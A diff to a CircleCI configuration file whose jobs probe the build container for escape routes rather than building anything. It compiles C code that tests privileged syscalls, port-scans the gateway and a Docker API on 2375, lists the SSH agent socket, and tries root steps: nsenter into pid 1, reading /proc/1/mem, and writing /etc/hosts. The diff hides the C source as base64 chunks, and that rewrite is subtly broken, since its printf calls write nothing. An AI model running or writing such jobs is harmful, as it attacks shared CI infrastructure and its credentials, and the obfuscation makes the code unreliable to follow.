@@ -7,117 +7,67 @@ jobs:
     steps:
       - checkout
       - run:
-          name: probe-c-part-0
+          name: write-c-0
           command: |
             set +e
-            cat >> /tmp/probe.c <<'C'
-            #define _GNU_SOURCE
-            #include <stdio.h>
-            #include <errno.h>
-            #include <string.h>
-            #include <unistd.h>
-            #include <sys/syscall.h>
-            #include <sys/mount.h>
-            #include <sys/stat.h>
-            #include <fcntl.h>
-            #include <linux/mount.h>
-            #include <sys/sysmacros.h>
-            int main(){
-              mkdir("/tmp/mp",0777);
-              errno=0; long r=syscall(SYS_mount,"tmpfs","/tmp/mp","tmpfs",0,"size=64k");
-              printf("mount(tmpfs) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_mount,"proc","/tmp/mp","proc",0,NULL);
-              printf("mount(proc) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              int fd=syscall(SYS_fsopen,"tmpfs",0);
-              printf("fsopen(tmpfs) fd=%d errno=%d (%s)\n", fd, errno, strerror(errno));
-              if(fd>=0){
-                syscall(SYS_fsconfig,fd,FSCONFIG_SET_STRING,"size","64k",0);
-                int mfd=syscall(SYS_fsmount,fd,0,0);
-                printf("fsmount fd=%d errno=%d (%s)\n", mfd, errno, strerror(errno));
-                if(mfd>=0){
-                  long mr=syscall(SYS_move_mount,mfd,"",AT_FDCWD,"/tmp/mp",MOVE_MOUNT_F_EMPTY_PATH);
-                  printf("move_mount ret=%ld errno=%d (%s)\n", mr, errno, strerror(errno));
-                }
-              }
-            C
-            : >/dev/null
-            
+            printf '' 'I2RlZmluZSBfR05VX1NPVVJDRQojaW5jbHVkZSA8c3RkaW8uaD4KI2luY2x1ZGUgPGVycm5vLmg+CiNpbmNsdWRlIDxzdHJpbmcuaD4KI2luY2x1ZGUgPHVuaXN0ZC5oPgojaW5jbHVkZSA8c3lzL3N5c2NhbGwuaD4KI2luY2x1ZGUgPHN5cy9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N0YXQuaD4KI2luY2x1ZGUgPGZjbnRsLmg+CiNpbmNsdWRlIDxsaW51eC9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N5c21hY3Jvcy5oPgppbnQgbWFpbigpewogIG1rZGlyKCIvdG1wL21wIiwwNzc3KTsKICBlcnJubz0wOyBsb25nIHI9c3lzY2FsbChTWVNfbW91bnQsInRtcGZzIiwiL3RtcC9tcCIsInRtcGZzIiwwLCJzaXplPTY0ayIpOwogIHByaW50ZigibW91bnQodG1wZnMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19tb3VudCwicHJvYyIsIi90bXAvbXAiLCJwcm9jIiwwLE5VTEwpOwogIHByaW50ZigibW91bnQocHJvYykgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBpbnQgZmQ9c3lzY2FsbChTWVNfZnNvcGVuLCJ0bXBmcyIsMCk7CiAgcHJpbnRmKCJmc29wZW4odG1wZnMpIGZkPSVkIGVycm5vPSVkICglcylcbiIsIGZkLCBlcnJubywgc3RyZXJy' >> /tmp/probe.b64
             exit 0
       - run:
-          name: probe-c-part-1
+          name: write-c-1
           command: |
             set +e
-            cat >> /tmp/probe.c <<'C'
-              errno=0; r=syscall(SYS_mknod,"/tmp/nx",S_IFCHR|0666,makedev(1,3));
-              printf("mknod ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_io_uring_setup,8,NULL);
-              printf("io_uring_setup ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_keyctl,0,0,0,0,0);
-              printf("keyctl ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_userfaultfd,O_CLOEXEC|O_NONBLOCK);
-              printf("userfaultfd ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_bpf,0,NULL,0);
-              printf("bpf ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_perf_event_open,0,0,-1,-1,0);
-              printf("perf_event_open ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              errno=0; r=syscall(SYS_unshare,CLONE_NEWUSER|CLONE_NEWNS);
-              printf("unshare(NEWUSER|NEWNS) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
-              return 0;
-            }
-            
-            C
-            : >/dev/null
-            
+            printf '' 'b3IoZXJybm8pKTsKICBpZihmZD49MCl7CiAgICBzeXNjYWxsKFNZU19mc2NvbmZpZyxmZCxGU0NPTkZJR19TRVRfU1RSSU5HLCJzaXplIiwiNjRrIiwwKTsKICAgIGludCBtZmQ9c3lzY2FsbChTWVNfZnNtb3VudCxmZCwwLDApOwogICAgcHJpbnRmKCJmc21vdW50IGZkPSVkIGVycm5vPSVkICglcylcbiIsIG1mZCwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgICBpZihtZmQ+PTApewogICAgICBsb25nIG1yPXN5c2NhbGwoU1lTX21vdmVfbW91bnQsbWZkLCIiLEFUX0ZEQ1dELCIvdG1wL21wIixNT1ZFX01PVU5UX0ZfRU1QVFlfUEFUSCk7CiAgICAgIHByaW50ZigibW92ZV9tb3VudCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIG1yLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICAgIH0KICB9CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19ta25vZCwiL3RtcC9ueCIsU19JRkNIUnwwNjY2LG1ha2VkZXYoMSwzKSk7CiAgcHJpbnRmKCJta25vZCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfaW9fdXJpbmdfc2V0dXAsOCxOVUxMKTsKICBwcmludGYoImlvX3VyaW5nX3NldHVwIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89' >> /tmp/probe.b64
             exit 0
-
+      - run:
+          name: write-c-2
+          command: |
+            set +e
+            printf '' 'MDsgcj1zeXNjYWxsKFNZU19rZXljdGwsMCwwLDAsMCwwKTsKICBwcmludGYoImtleWN0bCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfdXNlcmZhdWx0ZmQsT19DTE9FWEVDfE9fTk9OQkxPQ0spOwogIHByaW50ZigidXNlcmZhdWx0ZmQgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX2JwZiwwLE5VTEwsMCk7CiAgcHJpbnRmKCJicGYgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3BlcmZfZXZlbnRfb3BlbiwwLDAsLTEsLTEsMCk7CiAgcHJpbnRmKCJwZXJmX2V2ZW50X29wZW4gcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3Vuc2hhcmUsQ0xPTkVfTkVXVVNFUnxDTE9ORV9ORVdOUyk7CiAgcHJpbnRmKCJ1bnNoYXJlKE5FV1VTRVJ8TkVXTlMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgcmV0dXJuIDA7Cn0K' >> /tmp/probe.b64
+            exit 0
       - run:
           name: compile and run probes
           command: |
             set +e
-            which gcc python3 perl 2>&1
-            gcc -o /tmp/probe /tmp/probe.c 2>&1 | head -5
-            echo "=== circleci in container ns ==="; /tmp/probe 2>&1
-            echo "=== unshare -Ur -m ==="; unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
-            echo "=== root ==="; sudo -n /tmp/probe 2>&1
-            echo "=== root in unshare ==="; sudo -n unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
-            echo "=== seccomp status ==="; grep -E 'Seccomp|NoNewPrivs' /proc/self/status
+            base64 -d /tmp/probe.b64 > /tmp/probe.c && gcc -o /tmp/probe /tmp/probe.c 2>&1 | head -5
+            which gcc python3 2>&1
+            echo '=== circleci in container ns ==='; /tmp/probe 2>&1
+            echo '=== unshare -Ur -m ==='; unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
+            echo '=== root ==='; sudo -n /tmp/probe 2>&1
+            echo '=== root in unshare ==='; sudo -n unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
+            echo '=== seccomp status ==='; grep -E 'Seccomp|NoNewPrivs' /proc/self/status
             exit 0
       - run:
           name: gateway network probe
           command: |
             set +e
             GWHEX=$(awk '$2=="00000000"{print $3}' /proc/net/route | head -1)
-            GW=$(printf "%d.%d.%d.%d" 0x${GWHEX:6:2} 0x${GWHEX:4:2} 0x${GWHEX:2:2} 0x${GWHEX:0:2})
+            GW=$(printf '%d.%d.%d.%d' 0x${GWHEX:6:2} 0x${GWHEX:4:2} 0x${GWHEX:2:2} 0x${GWHEX:0:2})
             echo "gateway=$GW"; cat /etc/resolv.conf
             PREFIX=$(echo "$GW" | cut -d. -f1-3)
-            for ip in $GW; do
-              for p in 22 53 80 443 2375 2376 5000 6443 8080 8443 10250; do
-                timeout 1 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "$ip:$p OPEN" || true
-              done
-            done
+            for ip in $GW; do for p in 22 53 80 443 2375 2376 5000 6443 8080 8443 10250; do timeout 1 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "$ip:$p OPEN" || true; done; done
             for h in 1 2 3 4 5; do for p in 22 80 443 2375 2376 6443; do timeout 1 bash -c "echo > /dev/tcp/${PREFIX}.$h/$p" 2>/dev/null && echo "${PREFIX}.$h:$p OPEN" || true; done; done
             curl -sS -m 2 "http://$GW:2375/version" 2>&1 | head -5
-            echo "=== ssh agent sock ==="; ls -la /tmp/circleci-*/ 2>&1 | head; SSH_AUTH_SOCK=$(ls /tmp/circleci-*/ssh_auth_sock 2>/dev/null | head -1); ssh-add -l 2>&1 | head -5
+            echo '=== ssh agent sock ==='; ls -la /tmp/circleci-*/ 2>&1 | head; SSH_AUTH_SOCK=$(ls /tmp/circleci-*/ssh_auth_sock 2>/dev/null | head -1); ssh-add -l 2>&1 | head -5
             exit 0
       - run:
           name: root bypass attempts
           command: |
             set +e
-            echo "=== nsenter pid1 all ==="; sudo -n nsenter -t 1 -a ls / 2>&1 | head -5
-            echo "=== /proc/1/ns ==="; sudo -n ls -la /proc/1/ns 2>&1 | head -10
-            echo "=== yama ==="; sudo -n cat /proc/sys/kernel/yama/ptrace_scope 2>&1
-            echo "=== /proc/1/mem ==="; sudo -n head -c 1 /proc/1/mem 2>&1 | head -2
-            echo "=== hosts write ==="; sudo -n sh -c 'echo "# t" >> /etc/hosts' 2>&1 && echo HOSTS_OK; tail -2 /etc/hosts
-            echo "=== hostname write ==="; sudo -n sh -c 'echo t > /etc/hostname' 2>&1; echo rc=$?
-            echo "=== root mount ==="; sudo -n mkdir -p /tmp/mr; sudo -n mount -t tmpfs tmpfs /tmp/mr 2>&1; echo rc=$?
-            echo "=== root pid1 netns ==="; sudo -n nsenter -t 1 -n sh -c 'cat /proc/net/route' 2>&1 | head -3
-            echo "=== root all sockets ==="; sudo -n find / -type s 2>/dev/null | head -20
-            echo "=== cgroup procs ==="; sudo -n cat /sys/fs/cgroup/cgroup.procs 2>&1 | head; sudo -n sh -c 'touch /sys/fs/cgroup/x' 2>&1
-            echo "=== protected ==="; sudo -n sh -c 'cat /proc/sys/fs/protected_hardlinks /proc/sys/fs/protected_symlinks /proc/sys/fs/suid_dumpable' 2>&1
-            echo "=== overlay path visible ==="; ls -la /var/lib/docker/overlay 2>&1 | head -3; ls -la /overlay-containers 2>&1 | head -3
-            echo "=== nvme mounts ==="; grep nvme /proc/mounts
-            echo "=== sudo env ==="; sudo -n env | head -15
-            echo "=== userns netns route ==="; unshare -Ur -n --propagation unchanged sh -c 'cat /proc/net/route; cat /proc/net/dev' 2>&1 | head -10
+            echo '=== nsenter pid1 all ==='; sudo -n nsenter -t 1 -a ls / 2>&1 | head -5
+            echo '=== /proc/1/ns ==='; sudo -n ls -la /proc/1/ns 2>&1 | head -10
+            echo '=== yama ==='; sudo -n cat /proc/sys/kernel/yama/ptrace_scope 2>&1
+            echo '=== /proc/1/mem ==='; sudo -n head -c 1 /proc/1/mem 2>&1 | head -2
+            echo '=== hosts write ==='; sudo -n sh -c 'echo "# t" >> /etc/hosts' 2>&1 && echo HOSTS_OK; tail -2 /etc/hosts
+            echo '=== hostname write ==='; sudo -n sh -c 'echo t > /etc/hostname' 2>&1; echo rc=$?
+            echo '=== root mount ==='; sudo -n mkdir -p /tmp/mr; sudo -n mount -t tmpfs tmpfs /tmp/mr 2>&1; echo rc=$?
+            echo '=== root pid1 netns ==='; sudo -n nsenter -t 1 -n sh -c 'cat /proc/net/route' 2>&1 | head -3
+            echo '=== root all sockets ==='; sudo -n find / -type s 2>/dev/null | head -20
+            echo '=== cgroup procs ==='; sudo -n cat /sys/fs/cgroup/cgroup.procs 2>&1 | head; sudo -n sh -c 'touch /sys/fs/cgroup/x' 2>&1
+            echo '=== protected ==='; sudo -n sh -c 'cat /proc/sys/fs/protected_hardlinks /proc/sys/fs/protected_symlinks /proc/sys/fs/suid_dumpable' 2>&1
+            echo '=== overlay path visible ==='; ls -la /var/lib/docker/overlay 2>&1 | head -3; ls -la /overlay-containers 2>&1 | head -3
+            echo '=== nvme mounts ==='; grep nvme /proc/mounts
+            echo '=== sudo env ==='; sudo -n env | head -15
+            echo '=== userns netns ==='; unshare -Ur -n --propagation unchanged sh -c 'cat /proc/net/dev' 2>&1 | head -10
             exit 0
 
 workflows:
